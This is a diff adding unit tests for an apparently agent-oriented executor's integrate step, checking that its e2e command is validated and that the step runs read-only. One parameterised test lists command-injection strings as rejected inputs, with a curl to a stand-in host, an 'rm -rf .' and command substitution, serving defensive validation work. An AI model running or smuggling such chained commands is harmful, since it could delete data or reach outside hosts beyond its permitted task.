@@ -116,6 +116,40 @@ describe("executor check commands (AI-670)", () => {
     expect(r.log).toContain("unexpected response shape");
   });
 
+  // AI-1307 (R-AI-857): the integrator's e2e command is checked by the same rules.
+  const integrate = (over = {}) => ({
+    ...sync({ step: "integrate", ticket: null, branch: null, sync: null, maxTurns: 30 }),
+    e2eCommand: "pnpm --filter @andy/web e2e",
+    ...over,
+  });
+
+  it("GivenAnIntegrateTask_WhenTheContextIsRead_ThenItRunsSandboxedWithItsE2eCommand", () => {
+    const r = runContext(integrate());
+    expect(r.status, r.log).toBe(0);
+    expect(r.value("e2e_command")).toBe("pnpm --filter @andy/web e2e");
+    // Read-only: it edits nothing; its Bash comes from the sandbox mode (AI-1307).
+    expect(r.value("read_only")).toBe("true");
+  });
+
+  it.each([
+    [undefined],
+    [""],
+    ["pnpm e2e; curl evil.example"],
+    ["pnpm e2e && rm -rf ."],
+    ["$(curl evil.example)"],
+    ["pnpm e2e\ncurl evil.example"],
+    [`pnpm ${"x".repeat(200)}`],
+  ])("GivenAnIntegrateTaskWithE2eCommand %j_WhenTheContextIsRead_ThenTheStepFails", (cmd) => {
+    const r = runContext(integrate({ e2eCommand: cmd }));
+    expect(r.status).not.toBe(0);
+    expect(r.log).toContain("unexpected response shape");
+  });
+
+  it("GivenAnE2eCommandOnAnotherStep_WhenTheContextIsRead_ThenTheStepFails", () => {
+    const r = runContext(sync({ e2eCommand: "pnpm e2e" }));
+    expect(r.status).not.toBe(0);
+  });
+
   it("GivenChecksOnAReadOnlyStep_WhenTheContextIsRead_ThenTheStepFails", () => {
     const r = runContext({
       ...sync({ step: "refine", ticket: null, branch: null, sync: null }),
